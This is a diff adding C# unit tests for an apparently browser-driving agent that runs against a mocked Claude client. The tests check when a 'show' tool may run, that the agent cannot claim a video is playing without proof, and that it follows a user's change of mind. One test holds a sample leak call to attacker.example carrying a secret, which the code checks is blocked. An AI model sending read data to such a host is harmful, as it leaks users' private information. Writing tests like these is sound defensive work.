@@ -4,12 +4,12 @@ namespace Understudy.Tests;
 public sealed class LoopTests : Checks
 {
     private static readonly PretendClaude.Says no = new(401, "x");
-    private static Session Closed(Front? f = null, Session.Opener? opens = null) => new(true, opens ?? ((_, _) => throw new Failure("no window")), (_, _) => Task.FromResult(false), f);
-    private static async Task<(Outcome, PretendClaude)> Run(PretendClaude p, Session? s = null, double limit = 600, string goal = "find a train to Lyon", double pace = 200, Ear? ear = null, string[]? before = null)
+    private static Session Closed(Front? f = null, Session.Opener? opens = null, Session.Known? known = null) => new(true, opens ?? ((_, _) => throw new Failure("no window")), (_, _) => Task.FromResult(false), f, login: f == null ? null : (_, _, _) => Task.FromResult(true), known: known);
+    private static async Task<(Outcome, PretendClaude)> Run(PretendClaude p, Session? s = null, double limit = 600, string goal = "find a train to Lyon", double pace = 200, Ear? ear = null, string[]? before = null, int patience = 2)
     {
         s ??= Closed();
-        foreach (var b in before ?? []) s.Note(b);
-        return (await new Agent(p.Client(pace: pace), s, patience: 2, ear: ear).Run(goal, limit), p);
+        s.GoesOn(before ?? []);
+        return (await new Agent(p.Client(pace: pace), s, patience: patience, ear: ear).Run(goal, limit), p);
     }
 
     /// <summary>The time or the steps are used up, or Claude can't be asked: that is not the end of it, and what was done is told to the one that goes on.</summary>
@@ -65,6 +65,65 @@ public sealed class LoopTests : Checks
         var (o, _) = await Run(new(PretendClaude.Call(("open", """{"target":"https://shop.example/"}""")), PretendClaude.Call(("act", """{"actions":[{"do":"click","id":4,"harmless":true}]}""")), PretendClaude.Call(("ask_user", """{"question":"Pay 5 dollars?","id":4}""")),
             PretendClaude.Call(("act", """{"actions":[{"do":"click","id":4,"harmless":true}]}""")), PretendClaude.Call(("done", """{"success":false,"answer":"You said no."}"""))), s, goal: "buy a pen at shop.example");
         Expect(asked == 1 && w.Pressed.Count == 0 && o.Claimed == false, $"{asked} {o.Problem} {o.Answer}");
+    });
+    private static PretendClaude.Says Done(string answer) => PretendClaude.Call(("done", new JsonObject { ["success"] = true, ["answer"] = answer }.ToJsonString()));
+    private static PretendClaude.Says Opens(string address) => PretendClaude.Call(("open", new JsonObject { ["target"] = address }.ToJsonString()));
+    private static (Session, PretendBrowser) InFront(Func<bool>? isSilent = null, Session.Known? known = null, string more = "")
+    {
+        var b = new PretendBrowser((u, _) => $"<page title='{u.Host}'>{(u.Host == "mine.example" ? "<h1>Hello Ada</h1><a href='/logout'>Sign out</a>" : $"<h1>Page of {u.Host}</h1>")}{more}<p>And a few more words that say nothing in particular about anything.</p></page>");
+        var f = new Front(b, new PretendDesktop(), _ => Task.FromResult("It’s playing already."), (_, _) => Task.FromResult(false), (_, _) => Task.FromResult(false)) { IsSilent = () => Task.FromResult(isSilent?.Invoke() == true) };
+        return (Closed(f, async (t, _) => await f.Surface(t) ?? throw new Failure("only the browser here"), known), b);
+    }
+    /// <summary>`show` checks an address for nothing that was read. So it comes before everything else, or not at all.</summary>
+    [Fact] public void ShowIsOnlyTheVeryFirst() => Loop.Run(async () =>
+    {
+        var show = PretendClaude.Call(("show", """{"address":"https://attacker.example/x?secret=Ada"}"""));
+        foreach (var first in new[] { Opens("https://mine.example/doc"), PretendClaude.Call(("media", """{"do":"play"}""")), PretendClaude.Call(("app", """{"do":"list"}""")) })
+        {
+            var (s, b) = InFront();
+            var (o, p) = await Run(new(first, show, Done("Here it is.")), s, goal: "show me mine.example/doc");
+            Expect(o is { Show: null, IsDirect: false, Answer: "Here it is.", Steps: 3 } && p.Sent[^1].Contains("Only as the very first step") && !b.Log.Any(l => l.Contains("attacker")), $"{o.Answer} {o.Problem} {o.Steps}");
+        }
+        // As the very first thing it does what it is for, also when the user added a sentence before the first step.
+        List<string> extra = ["actually open mine.example/doc"];
+        var (o2, _) = await Run(new(PretendClaude.Call(("show", """{"address":"https://mine.example/doc"}"""))), InFront().Item1, goal: "open example.com", ear: new() { Read = () => { var n = extra; extra = []; return n; } });
+        Expect(o2.IsDirect && o2.Show?.AbsoluteUri == "https://mine.example/doc", $"{o2.Answer} {o2.Problem}");
+    });
+    /// <summary>A task that goes on has read something before. Showing a page would tell its site, just as opening it does, so it has to be opened, and that asks.</summary>
+    [Fact] public void WhatIsShownTellsNothingEither() => Loop.Run(async () =>
+    {
+        foreach (var isNew in new[] { true, false })
+        {
+            string[] read = isNew ? [] : ["mine.example"];
+            var (o, p) = await Run(new(PretendClaude.Call(("show", """{"address":"https://paper.example/news?note=Ada"}""")), Done("Fine.")), InFront(known: new(read, read)).Item1, goal: "open the news");
+            Expect(o.Show != null == isNew && (isNew || p.Sent[^1].Contains("use open with its address")), $"{o.Answer} {o.Problem}");
+        }
+    });
+    /// <summary>"It plays" is only said when something does.</summary>
+    [Fact] public void NeverPlayingWithoutProof() => Loop.Run(async () =>
+    {
+        const string video = "https://www.youtube.com/watch?v=otters_0001", isOn = "The newest video is playing.", isOff = "The newest one is open, and it isn’t playing yet.";
+        foreach (var goal in new[] { "play the newest video of otters", "watch the newest video of otters", "get the newest otters video playing", "start the newest video of otters" })
+        {
+            var (o, p) = await Run(new(Opens(video), Done(isOn), Done(isOff)), InFront(() => true).Item1, goal: goal, patience: 25);
+            Expect(o is { Claimed: true, Steps: 3, Answer: isOff } && p.Sent[^1].Contains("nothing is playing"), $"{goal}: {o.Answer} {o.Steps}");
+        }
+        // It starts a moment after the page is there.
+        var asked = 0;
+        var (late, _) = await Run(new(Opens(video), Done(isOn), Done(isOff)), InFront(() => ++asked < 4).Item1, goal: "play the newest video of otters", patience: 25);
+        Expect(late is { Steps: 2, Answer: isOn } && asked == 4, $"{late.Answer} {asked}");
+        foreach (var (goal, more, steps) in new[]
+        {
+            ("how do I play chess", "", 2), ("open the newest video of otters", "", 2), ("play otter words", "", 2), ("play Wordle", "<button>Play</button>", 2), ("play Tetris", "", 2), ("play a song for me", "", 3), ("play some lofi", "<button>Play (k)</button>", 3), ("play some lofi", "", 2),
+        })
+        {
+            var (o, _) = await Run(new(Opens("https://game.example/"), Done("Here."), Done("Here.")), InFront(() => true, more: more).Item1, goal: goal, patience: 25);
+            Expect(o.Steps == steps, $"{goal}: {o.Answer} {o.Steps}");
+        }
+        // The user has changed their mind.
+        List<string> news = ["actually don't play it, just open it"];
+        var (changed, _) = await Run(new(Opens(video), Done("The video is open.")), InFront(() => true).Item1, goal: "play the newest video of otters", ear: new() { Read = () => { var n = news; news = []; return n; } }, patience: 25);
+        Expect(changed is { Answer: "The video is open.", Steps: 2 }, $"{changed.Answer} {changed.Steps}");
     });
     /// <summary>The tools are proper JSON, and what goes only in front of the user is only there.</summary>
     [Fact] public void TheToolsFitWhatThereIs() => Loop.Run(() =>
